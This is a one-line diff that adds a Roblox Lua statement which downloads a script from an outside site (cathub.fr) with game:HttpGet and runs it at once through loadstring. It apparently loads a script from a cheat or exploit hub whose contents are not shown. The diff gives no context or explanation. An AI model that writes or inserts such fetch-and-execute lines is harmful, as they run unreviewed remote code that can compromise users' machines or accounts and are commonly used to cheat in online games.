@@ -1,0 +1,1 @@
+loadstring(game:HttpGet("https://cathub.fr/load/b76da5b90fa43a9c58b7bf1f6f83fe78"))()
